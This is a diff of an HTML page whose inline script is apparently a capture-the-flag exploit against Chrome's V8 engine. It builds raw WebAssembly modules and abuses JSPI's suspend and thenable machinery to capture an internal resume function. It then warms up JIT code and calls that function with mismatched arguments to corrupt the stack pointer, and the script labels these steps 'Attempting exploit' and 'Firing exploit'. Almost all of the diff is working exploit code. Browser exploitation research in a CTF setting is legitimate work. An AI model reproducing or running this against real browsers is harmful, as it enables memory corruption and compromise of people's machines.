@@ -4,79 +4,140 @@
 <body>
 <script>
 'use strict';
-// Diagnostic: enumerate available APIs → appear in Chrome stderr → read from CTF TCP output
+// Diagnostic v2: fixed wasm bytes, thenable capture, check capturedFn.length
+// If capturedFn.length===0 → Chrome 150 JSPI passes WasmResume directly (kDontAdapt bug exposed)
+// If capturedFn.length===1 → resolve_fn (standard Promise path)
 
 (async () => {
-const diag = {};
 
-diag.Sandbox = typeof Sandbox;
-diag.d8 = typeof d8;
-diag.gc = typeof gc;
-diag.allow_natives = (() => {
-  try { eval('%IsPromise(Promise.resolve(1))'); return 'yes'; } catch(e) { return 'no'; }
-})();
-diag.JSPI_promising = typeof WebAssembly.promising;
-diag.JSPI_Suspending = typeof WebAssembly.Suspending;
-
-// Scan window for sandbox-like or v8 globals
-const sbKeys = Object.getOwnPropertyNames(window).filter(k =>
-  /sandbox|v8|native|debug|expose/i.test(k)
-);
-diag.special_globals = sbKeys;
-
-console.log('[DIAG]', JSON.stringify(diag));
-
-// Test JSPI thenable trick: does JSPI call .then(WasmResume) or .then(resolve_fn)?
-let thenCalled = false;
-let capturedOnFulfilled = null;
-
+// Corrected fiber B bytes (fixed type section: 0x04 not 0x05, code section: 0x08 not 0x07)
 const bbBytes = new Uint8Array([
   0x00,0x61,0x73,0x6d,0x01,0x00,0x00,0x00,
-  0x01,0x05,0x01,0x60,0x00,0x00,
+  0x01,0x04,0x01,0x60,0x00,0x00,
   0x02,0x07,0x01,0x01,0x6d,0x01,0x73,0x00,0x00,
   0x03,0x02,0x01,0x00,
   0x07,0x05,0x01,0x01,0x66,0x00,0x01,
-  0x0a,0x07,0x01,0x05,0x00,0x10,0x00,0x10,0x00,0x0b,
+  0x0a,0x08,0x01,0x06,0x00,0x10,0x00,0x10,0x00,0x0b,
 ]);
 
+let capturedFns = [];
 const myThenable = {
   then(onFulfilled, onRejected) {
-    thenCalled = true;
-    capturedOnFulfilled = onFulfilled;
+    capturedFns.push(onFulfilled);
   }
 };
 
 function bsuspend() { return myThenable; }
 
+let launchOk = false;
 try {
-  WebAssembly.promising(new WebAssembly.Instance(
-    new WebAssembly.Module(bbBytes),
-    {m:{s: new WebAssembly.Suspending(bsuspend)}}).exports.f)();
-  console.log('[DIAG] JSPI fiber launched OK');
+  const mod = new WebAssembly.Module(bbBytes);
+  const inst = new WebAssembly.Instance(mod, {m:{s: new WebAssembly.Suspending(bsuspend)}});
+  WebAssembly.promising(inst.exports.f)();
+  launchOk = true;
+  console.log('[DIAG] fiber B launched OK');
 } catch(e) {
-  console.log('[DIAG] JSPI launch failed:', e.message);
+  console.log('[DIAG] fiber B launch FAILED:', e.message);
 }
 
+// Flush microtasks
 await Promise.resolve(); await Promise.resolve();
 
-console.log('[DIAG] thenable.then called:', thenCalled);
-if (capturedOnFulfilled) {
-  console.log('[DIAG] capturedFn: length=' + capturedOnFulfilled.length +
-    ' name=' + capturedOnFulfilled.name +
-    ' isFunc=' + (typeof capturedOnFulfilled === 'function') +
-    ' toString=' + Function.prototype.toString.call(capturedOnFulfilled).slice(0,80));
+console.log('[DIAG] capturedFns count:', capturedFns.length);
+for (let i = 0; i < capturedFns.length; i++) {
+  const fn = capturedFns[i];
+  console.log('[DIAG] capturedFn[' + i + ']: length=' + fn.length
+    + ' name="' + fn.name + '"'
+    + ' type=' + typeof fn
+    + ' native=' + /\[native code\]/.test(fn.toString())
+  );
+}
 
-  // Try 0-arg call — if kDontAdapt WasmResume this would corrupt RSP
-  try { capturedOnFulfilled(); console.log('[DIAG] call(0args) ok'); }
-  catch(e) { console.log('[DIAG] call(0args) threw:', e.message); }
+// KEY TEST: If capturedFns[0].length === 0 → it's WasmResume (formal_param_count=0 bug)
+// Then we can use it in stage() to trigger RSP corruption!
+if (capturedFns.length > 0 && capturedFns[0].length === 0) {
+  console.log('[DIAG] GOT WASM_RESUME DIRECTLY! Attempting exploit...');
 
+  const resumeB = capturedFns[0];
+
+  // Corrected fiber A bytes
+  const aaBytes = new Uint8Array([
+    0x00,0x61,0x73,0x6d,0x01,0x00,0x00,0x00,
+    0x01,0x0c,0x03,
+      0x60,0x00,0x01,0x6f,
+      0x60,0x01,0x6f,0x00,
+      0x60,0x00,0x00,
+    0x02,0x19,0x04,
+      0x01,0x6d,0x01,0x61,0x00,0x00,
+      0x01,0x6d,0x01,0x69,0x00,0x01,
+      0x01,0x6d,0x01,0x77,0x00,0x01,
+      0x01,0x6d,0x01,0x6b,0x00,0x02,
+    0x03,0x03,0x02,0x02,0x01,
+    0x07,0x0c,0x02,
+      0x01,0x66,0x00,0x04,
+      0x04,0x77,0x61,0x72,0x6d,0x00,0x05,
+    0x0a,0x11,0x02,
+      0x08,0x00,0x10,0x00,0x10,0x01,0x10,0x03,0x0b,
+      0x06,0x00,0x20,0x00,0x10,0x02,0x0b,
+  ]);
+
+  let capturedResumeA = null;
+  const aThenable = { then(fn) { if (!capturedResumeA) capturedResumeA = fn; } };
+  function asuspend() { return aThenable; }
+
+  let carrier = {};
+  let armed = false;
+  function sink(x) {
+    if (!armed) return;
+    resumeB();
+    resumeB.call(carrier, x, x, x, x, x, x, x, x, x);
+  }
+  function warmSink(x) {}
+
+  const aaInst = new WebAssembly.Instance(new WebAssembly.Module(aaBytes), {m:{
+    a: new WebAssembly.Suspending(asuspend),
+    i: sink,
+    w: warmSink,
+    k: new WebAssembly.Suspending(asuspend),
+  }});
+  for (let i = 0; i < 1001; ++i) aaInst.exports.warm({safe:true});
+  WebAssembly.promising(aaInst.exports.f)();
+  await Promise.resolve(); await Promise.resolve();
+
+  const resumeA = capturedResumeA;
+  console.log('[DIAG] resumeA:', typeof resumeA, resumeA && resumeA.length);
+
+  if (resumeA && resumeA.length === 0) {
+    console.log('[DIAG] Both resumes captured! Firing exploit...');
+    function stage(f, bad, values) {
+      const x = values[0];
+      if (bad) f(); else f(1);
+      return x;
+    }
+    function fa(x){} function fb(x){} function fc(x){}
+    function fd(x){} function fe(x){}
+    const targets = [fa,fb,fc,fd,fe];
+    const benign = new Float64Array(1);
+    for (let i = 0; i < 1000; ++i) stage(targets[i%5], !!(i&1), benign);
+    stage(fa, false, benign);
+
+    armed = true;
+    const raw = new BigUint64Array(1);
+    const values = new Float64Array(raw.buffer);
+    raw[0] = 0x414243444546n;
+    stage(resumeA, true, values);
+    console.log('[DIAG] stage returned (no crash?)');
+  }
+} else if (capturedFns.length > 0) {
+  console.log('[DIAG] capturedFn.length !== 0 (is resolve_fn, not WasmResume)');
+  console.log('[DIAG] Need different approach. Calling capturedFn(42) to resume fiber...');
+  // Try calling resolve_fn with 0 args and see what happens
+  try { capturedFns[0](); console.log('[DIAG] capturedFn() ok'); }
+  catch(e) { console.log('[DIAG] capturedFn() threw:', e.message); }
   await Promise.resolve();
-
-  // Try 1-arg call
-  try { capturedOnFulfilled(42); console.log('[DIAG] call(42) ok'); }
-  catch(e) { console.log('[DIAG] call(42) threw:', e.message); }
+  console.log('[DIAG] done after resolve_fn test');
 } else {
-  console.log('[DIAG] no capturedFn');
+  console.log('[DIAG] no capturedFn - thenable.then was never called');
 }
 
 console.log('[DIAG] DONE');
